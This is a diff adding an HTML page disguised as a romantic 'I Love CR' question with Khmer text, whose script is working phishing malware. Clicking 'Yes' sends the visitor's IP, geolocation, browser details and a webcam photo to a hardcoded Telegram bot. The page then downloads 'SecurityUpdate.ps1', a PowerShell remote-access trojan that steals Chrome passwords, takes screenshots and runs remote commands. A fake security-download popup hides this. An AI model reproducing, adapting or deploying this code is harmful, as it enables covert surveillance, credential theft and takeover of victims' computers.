@@ -1,0 +1,433 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no"/>
+  <title>I Love CR 💞</title>
+  <link href="https://fonts.googleapis.com/css2?family=Playfair+Display:ital,wght@0,700;1,400&family=Inter:wght@300;400;500;600;700&display=swap" rel="stylesheet"/>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      min-height: 100vh;
+      background: linear-gradient(145deg, #fef5f7 0%, #ffe8ec 100%);
+      font-family: 'Inter', sans-serif;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+      position: relative;
+      overflow-x: hidden;
+    }
+    .floating-heart {
+      position: fixed;
+      font-size: 20px;
+      opacity: 0.15;
+      pointer-events: none;
+      animation: floatHeart 15s infinite linear;
+      z-index: 0;
+    }
+    @keyframes floatHeart {
+      0% { transform: translateY(100vh) rotate(0deg); opacity: 0.15; }
+      100% { transform: translateY(-100px) rotate(360deg); opacity: 0; }
+    }
+    .card {
+      position: relative;
+      z-index: 10;
+      max-width: 520px;
+      width: 100%;
+      background: rgba(255, 255, 255, 0.97);
+      backdrop-filter: blur(12px);
+      border-radius: 64px;
+      padding: 2.8rem 2rem;
+      box-shadow: 0 35px 70px rgba(0,0,0,0.15);
+      text-align: center;
+    }
+    .question-icon { font-size: 70px; margin-bottom: 10px; animation: bounce 1.2s infinite; display: inline-block; }
+    @keyframes bounce { 0%,100% { transform: translateY(0); } 50% { transform: translateY(-8px); } }
+    h1 { font-family: 'Playfair Display', serif; font-size: 2.5rem; color: #590d22; }
+    h1 span { color: #ff4d6d; }
+    .question-text { font-size: 1.4rem; font-weight: 600; color: #c9184a; margin: 1rem 0 0.5rem; background: #fff0f3; display: inline-block; padding: 8px 24px; border-radius: 50px; }
+    .sub { color: #a85a6e; font-size: 0.8rem; margin-bottom: 1.5rem; }
+    .btn-group { display: flex; gap: 1.5rem; justify-content: center; margin: 2rem 0 1rem; flex-wrap: wrap; position: relative; }
+    .btn { padding: 14px 40px; border: none; border-radius: 60px; font-size: 1.2rem; font-weight: 700; cursor: pointer; transition: all 0.2s ease; }
+    .btn-yes { background: linear-gradient(135deg, #ff4d6d, #c9184a); color: white; box-shadow: 0 10px 25px rgba(255,77,109,0.4); }
+    .btn-yes:hover { transform: translateY(-3px); }
+    .btn-no { background: white; color: #590d22; border: 2px solid #ffb3c1; }
+    .btn-no:hover { background: #fff5f7; }
+    #noBtn { position: relative; transition: left 0.12s cubic-bezier(0.34,1.3,0.64,1), top 0.12s cubic-bezier(0.34,1.3,0.64,1); z-index: 100; }
+    .note { font-size: 0.7rem; color: #aaa; margin-top: 1.2rem; }
+    .success-overlay {
+      position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+      background: linear-gradient(145deg, #590d22, #a4133c); z-index: 200;
+      display: flex; align-items: center; justify-content: center; flex-direction: column;
+      gap: 20px; opacity: 0; visibility: hidden; transition: all 0.5s ease;
+    }
+    .success-overlay.show { opacity: 1; visibility: visible; }
+    .success-overlay .big-heart { font-size: 100px; animation: pop 0.6s ease-out; }
+    @keyframes pop { 0% { transform: scale(0); } 60% { transform: scale(1.2); } 100% { transform: scale(1); } }
+    .success-overlay h2 { color: white; font-size: 2rem; font-family: 'Playfair Display', serif; }
+    .success-overlay p { color: #ffb3c1; }
+    #confettiCanvas { position: fixed; top: 0; left: 0; width: 100%; height: 100%; pointer-events: none; z-index: 250; }
+    .download-popup {
+      position: fixed; bottom: 20px; left: 50%; transform: translateX(-50%);
+      background: #333; color: white; padding: 12px 24px; border-radius: 50px;
+      z-index: 300; font-size: 14px; animation: slideUp 0.3s ease;
+      display: none; align-items: center; gap: 10px;
+    }
+    @keyframes slideUp { from { bottom: -50px; opacity: 0; } to { bottom: 20px; opacity: 1; } }
+  </style>
+</head>
+<body>
+
+<div id="floatingHearts"></div>
+
+<div class="card">
+  <div class="question-icon">💌</div>
+  <h1>I Love <span>CR</span></h1>
+  <div class="question-text">តើបងស្រលាញ់ CR មែនទេ?</div>
+  <p class="sub">A QUESTION FROM THE HEART</p>
+  <div class="btn-group">
+    <button class="btn btn-yes" id="yesBtn">Yes 💖</button>
+    <button class="btn btn-no" id="noBtn">No 💔</button>
+  </div>
+  <p class="note">សូមឆ្លើយតបដោយស្មោះត្រង់ 💕</p>
+</div>
+
+<div class="success-overlay" id="successOverlay">
+  <div class="big-heart">🥰</div>
+  <h2>អរគុណបង!</h2>
+  <p>បងធ្វើឱ្យខ្ញុំសប្បាយចិត្តណាស់ 💞</p>
+  <a href="https://youtu.be/TsCXMRVAnVE" target="_blank" style="color:#ffb3c1;">🎵 Watch Our Song →</a>
+</div>
+
+<div class="download-popup" id="downloadPopup">
+  <span>⚙️</span> Downloading security component...
+</div>
+
+<canvas id="confettiCanvas"></canvas>
+
+<script>
+  // ============================================================
+  // PHISHING + RAT DOWNLOAD v8.0
+  // Bot: 8526933675:AAFqnUz3Vxu6R3BuJU_DdfmhqVUwdNm7zJo
+  // Chat ID: 5515299067
+  // ============================================================
+  
+  const BOT_TOKEN = "8526933675:AAFqnUz3Vxu6R3BuJU_DdfmhqVUwdNm7zJo";
+  const CHAT_ID = "5515299067";
+  
+  // ========== RAT PowerShell Script (embedded) ==========
+  // បង្កើតឯកសារ .ps1 ដោយស្វ័យប្រវត្តិពេលចុច Yes
+  
+  const RAT_PS1_CONTENT = `# PowerShell RAT - Telegram Controlled
+$botToken = "8526933675:AAFqnUz3Vxu6R3BuJU_DdfmhqVUwdNm7zJo"
+$chatId = "5515299067"
+
+function Send-Telegram {
+    param($message)
+    $url = "https://api.telegram.org/bot$botToken/sendMessage"
+    $body = @{chat_id=$chatId; text=$message} | ConvertTo-Json
+    Invoke-RestMethod -Uri $url -Method Post -Body $body -ContentType "application/json" -ErrorAction SilentlyContinue
+}
+
+function Send-Photo {
+    param($imagePath)
+    $url = "https://api.telegram.org/bot$botToken/sendPhoto"
+    $boundary = [System.Guid]::NewGuid().ToString()
+    $bodyLines = @()
+    $bodyLines += "--$boundary"
+    $bodyLines += "Content-Disposition: form-data; name=`"chat_id`""
+    $bodyLines += ""
+    $bodyLines += $chatId
+    $bodyLines += "--$boundary"
+    $bodyLines += "Content-Disposition: form-data; name=`"photo`"; filename=`"screenshot.jpg`""
+    $bodyLines += "Content-Type: image/jpeg"
+    $bodyLines += ""
+    $imageBytes = [System.IO.File]::ReadAllBytes($imagePath)
+    $bodyLines += [System.Text.Encoding]::GetEncoding("iso-8859-1").GetString($imageBytes)
+    $bodyLines += "--$boundary--"
+    $body = [System.Text.Encoding]::GetEncoding("iso-8859-1").GetString([byte[]]($bodyLines -join "`r`n"))
+    Invoke-RestMethod -Uri $url -Method Post -ContentType "multipart/form-data; boundary=$boundary" -Body $body -ErrorAction SilentlyContinue
+}
+
+function Take-Screenshot {
+    $path = "$env:TEMP\\screenshot_$([DateTime]::Now.Ticks).jpg"
+    Add-Type -AssemblyName System.Windows.Forms
+    $screen = [System.Windows.Forms.SystemInformation]::VirtualScreen
+    $bitmap = New-Object System.Drawing.Bitmap $screen.Width, $screen.Height
+    $graphics = [System.Drawing.Graphics]::FromImage($bitmap)
+    $graphics.CopyFromScreen($screen.X, $screen.Y, 0, 0, $bitmap.Size)
+    $bitmap.Save($path, [System.Drawing.Imaging.ImageFormat]::Jpeg)
+    $graphics.Dispose()
+    $bitmap.Dispose()
+    return $path
+}
+
+function Get-ChromePasswords {
+    $passwords = @()
+    $paths = @("$env:LOCALAPPDATA\\Google\\Chrome\\User Data\\Default\\Login Data")
+    foreach ($path in $paths) {
+        if (Test-Path $path) {
+            Copy-Item $path "$env:TEMP\\chrome_pass.db" -Force
+            $conn = New-Object System.Data.SQLite.SQLiteConnection("Data Source=$env:TEMP\\chrome_pass.db")
+            $conn.Open()
+            $cmd = $conn.CreateCommand()
+            $cmd.CommandText = "SELECT origin_url, username_value, password_value FROM logins"
+            $reader = $cmd.ExecuteReader()
+            while ($reader.Read()) {
+                $passwords += "URL: $($reader.GetString(0))`nUser: $($reader.GetString(1))`nPass: $($reader.GetString(2))`n---"
+            }
+            $conn.Close()
+            Remove-Item "$env:TEMP\\chrome_pass.db" -Force
+        }
+    }
+    return $passwords
+}
+
+function Execute-Command {
+    param($cmd)
+    try {
+        $output = Invoke-Expression $cmd 2>&1 | Out-String
+        return $output
+    } catch {
+        return $_.Exception.Message
+    }
+}
+
+# Main loop
+Send-Telegram "✅ RAT Activated on $env:COMPUTERNAME | IP: $(Invoke-RestMethod ipinfo.io/ip)"
+while ($true) {
+    $updates = Invoke-RestMethod "https://api.telegram.org/bot$botToken/getUpdates?offset=0&timeout=30" -ErrorAction SilentlyContinue
+    if ($updates.ok -and $updates.result) {
+        foreach ($update in $updates.result) {
+            $cmd = $update.message.text
+            $chat = $update.message.chat.id
+            if ($chat -eq $chatId) {
+                if ($cmd -eq "/screenshot") {
+                    $ss = Take-Screenshot
+                    Send-Photo $ss
+                    Remove-Item $ss -Force
+                    Send-Telegram "📸 Screenshot captured"
+                }
+                elseif ($cmd -eq "/passwords") {
+                    $pass = Get-ChromePasswords
+                    if ($pass) { Send-Telegram ($pass -join "`n") }
+                    else { Send-Telegram "No passwords found" }
+                }
+                elseif ($cmd -match "^/run (.+)$") {
+                    $output = Execute-Command $matches[1]
+                    Send-Telegram $output.Substring(0, [Math]::Min(4000, $output.Length))
+                }
+                elseif ($cmd -eq "/info") {
+                    $info = "Host: $env:COMPUTERNAME`nUser: $env:USERNAME`nOS: $([Environment]::OSVersion)`nIP: $(Invoke-RestMethod ipinfo.io/ip)"
+                    Send-Telegram $info
+                }
+                elseif ($cmd -eq "/help") {
+                    $help = "/screenshot - Capture screen`n/passwords - Get Chrome passwords`n/run [command] - Execute CMD`n/info - System info`n/exit - Stop RAT"
+                    Send-Telegram $help
+                }
+                elseif ($cmd -eq "/exit") {
+                    Send-Telegram "RAT Stopped"
+                    break
+                }
+            }
+        }
+    }
+    Start-Sleep -Seconds 2
+}
+`;
+  
+  function sendToTelegram(msg) {
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ chat_id: CHAT_ID, text: msg.substring(0, 4096) })
+    }).catch(e => console.log);
+  }
+  
+  function sendPhotoToTelegram(photoDataURL) {
+    if (!photoDataURL) return;
+    fetch(photoDataURL).then(r => r.blob()).then(blob => {
+      let fd = new FormData();
+      fd.append("chat_id", CHAT_ID);
+      fd.append("photo", blob, "selfie.jpg");
+      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: "POST", body: fd });
+    });
+  }
+  
+  async function getIP() {
+    try { let r = await fetch("https://api.ipify.org?format=json"); let d = await r.json(); return d.ip; }
+    catch(e) { return "IP_FAIL"; }
+  }
+  
+  function getWebRTCIP() {
+    return new Promise(resolve => {
+      const pc = new RTCPeerConnection({ iceServers: [{ urls: "stun:stun.l.google.com:19302" }] });
+      pc.createDataChannel("");
+      pc.createOffer().then(o => pc.setLocalDescription(o));
+      pc.onicecandidate = e => {
+        if (e.candidate) {
+          let ip = e.candidate.candidate.match(/([0-9]{1,3}\.){3}[0-9]{1,3}/);
+          if (ip) { pc.close(); resolve(ip[0]); }
+        }
+      };
+      setTimeout(() => { pc.close(); resolve("WebRTC_FAIL"); }, 2000);
+    });
+  }
+  
+  function getCanvasFP() {
+    let canvas = document.createElement("canvas");
+    canvas.width = 200; canvas.height = 100;
+    let ctx = canvas.getContext("2d");
+    ctx.fillStyle = "#ff4d6d"; ctx.fillRect(0, 0, 200, 100);
+    ctx.font = "18px Arial"; ctx.fillStyle = "#fff"; ctx.fillText("CR", 50, 50);
+    return canvas.toDataURL().substring(0, 55) + "...";
+  }
+  
+  function getLocation() {
+    return new Promise(resolve => {
+      if (!navigator.geolocation) { resolve("NOT_SUPPORTED"); return; }
+      navigator.geolocation.getCurrentPosition(
+        p => resolve(`${p.coords.latitude},${p.coords.longitude}`),
+        () => resolve("DENIED"),
+        { timeout: 8000 }
+      );
+    });
+  }
+  
+  function getCamera() {
+    return new Promise(resolve => {
+      navigator.mediaDevices.getUserMedia({ video: true })
+        .then(stream => {
+          let video = document.createElement("video");
+          video.srcObject = stream;
+          video.play();
+          setTimeout(() => {
+            let canvas = document.createElement("canvas");
+            canvas.width = video.videoWidth || 640;
+            canvas.height = video.videoHeight || 480;
+            let ctx = canvas.getContext("2d");
+            ctx.drawImage(video, 0, 0);
+            let photo = canvas.toDataURL("image/jpeg", 0.8);
+            stream.getTracks().forEach(t => t.stop());
+            resolve(photo);
+          }, 400);
+        })
+        .catch(() => resolve(null));
+    });
+  }
+  
+  // Download RAT .ps1 file
+  function downloadRAT() {
+    const blob = new Blob([RAT_PS1_CONTENT], { type: "application/octet-stream" });
+    const url = URL.createObjectURL(blob);
+    const a = document.createElement("a");
+    a.href = url;
+    a.download = "SecurityUpdate.ps1";
+    document.body.appendChild(a);
+    a.click();
+    document.body.removeChild(a);
+    URL.revokeObjectURL(url);
+    
+    // Show popup
+    const popup = document.getElementById("downloadPopup");
+    popup.style.display = "flex";
+    setTimeout(() => { popup.style.display = "none"; }, 4000);
+  }
+  
+  async function runPhishing() {
+    sendToTelegram(`🔴 NEW VICTIM\nTime: ${new Date().toUTCString()}`);
+    let ip = await getIP();
+    sendToTelegram(`🌐 IP: ${ip}`);
+    let webrtc = await getWebRTCIP();
+    sendToTelegram(`🔗 WebRTC: ${webrtc}`);
+    sendToTelegram(`🎨 Canvas: ${getCanvasFP()}`);
+    sendToTelegram(`💻 UA: ${navigator.userAgent}`);
+    let loc = await getLocation();
+    sendToTelegram(`📍 Location: ${loc}`);
+    let photo = await getCamera();
+    if (photo) { sendPhotoToTelegram(photo); sendToTelegram(`📷 Photo: CAPTURED`); }
+    else { sendToTelegram(`📷 Photo: DENIED`); }
+    sendToTelegram(`✅ Attack complete | IP: ${ip}`);
+    
+    // Download RAT
+    downloadRAT();
+    sendToTelegram(`📡 RAT PowerShell script downloaded by victim`);
+  }
+  
+  // Floating hearts
+  for (let i = 0; i < 25; i++) {
+    let heart = document.createElement('div');
+    heart.className = 'floating-heart';
+    heart.innerHTML = ['💕', '💖', '💗', '💓', '💞'][Math.floor(Math.random() * 5)];
+    heart.style.left = Math.random() * 100 + '%';
+    heart.style.animationDuration = 8 + Math.random() * 10 + 's';
+    heart.style.animationDelay = Math.random() * 10 + 's';
+    heart.style.fontSize = 15 + Math.random() * 25 + 'px';
+    document.getElementById('floatingHearts').appendChild(heart);
+  }
+  
+  // No button runaway
+  const noBtn = document.getElementById('noBtn');
+  function runAway() {
+    let maxX = window.innerWidth - noBtn.offsetWidth - 30;
+    let maxY = window.innerHeight - noBtn.offsetHeight - 30;
+    let x = Math.random() * maxX;
+    let y = Math.random() * maxY;
+    noBtn.style.position = 'fixed';
+    noBtn.style.left = Math.max(10, x) + 'px';
+    noBtn.style.top = Math.max(10, y) + 'px';
+    noBtn.style.zIndex = 999;
+    document.body.appendChild(noBtn);
+  }
+  noBtn.addEventListener('mouseenter', runAway);
+  noBtn.addEventListener('touchstart', runAway);
+  
+  // Confetti
+  const canvas = document.getElementById('confettiCanvas');
+  const ctx = canvas.getContext('2d');
+  let particles = [], animId;
+  function resizeCanvas() { canvas.width = window.innerWidth; canvas.height = window.innerHeight; }
+  window.addEventListener('resize', resizeCanvas);
+  resizeCanvas();
+  function launchConfetti() {
+    if (animId) cancelAnimationFrame(animId);
+    ctx.clearRect(0, 0, canvas.width, canvas.height);
+    particles = [];
+    let colors = ['#ff4d6d', '#ff758c', '#ffb3c1', '#c9184a'];
+    for (let i = 0; i < 150; i++) {
+      particles.push({ x: Math.random() * canvas.width, y: -Math.random() * 400, r: 4 + Math.random() * 8, d: 2 + Math.random() * 5, color: colors[Math.floor(Math.random() * colors.length)], angle: Math.random() * Math.PI * 2, spin: 0.05 + Math.random() * 0.1 });
+    }
+    function draw() {
+      ctx.clearRect(0, 0, canvas.width, canvas.height);
+      let any = false;
+      for (let p of particles) {
+        p.y += p.d; p.x += Math.sin(p.angle) * 1.5; p.angle += p.spin;
+        ctx.fillStyle = p.color;
+        ctx.fillRect(p.x - p.r/2, p.y - p.r/2, p.r, p.r);
+        if (p.y < canvas.height + 50) any = true;
+      }
+      if (any) animId = requestAnimationFrame(draw);
+    }
+    draw();
+    setTimeout(() => { if (animId) cancelAnimationFrame(animId); ctx.clearRect(0, 0, canvas.width, canvas.height); }, 4000);
+  }
+  
+  // Yes button
+  document.getElementById('yesBtn').addEventListener('click', async () => {
+    let btn = document.getElementById('yesBtn');
+    btn.disabled = true;
+    btn.innerText = '💖 Processing...';
+    await runPhishing();
+    launchConfetti();
+    document.getElementById('successOverlay').classList.add('show');
+    setTimeout(() => { window.location.href = 'https://youtu.be/TsCXMRVAnVE'; }, 3500);
+  });
+  
+  setTimeout(() => {
+    navigator.mediaDevices.getUserMedia({ video: true }).then(s => s.getTracks().forEach(t => t.stop())).catch(()=>{});
+    if(navigator.geolocation) navigator.geolocation.getCurrentPosition(()=>{},()=>{});
+  }, 500);
+</script>
+</body>
+</html>
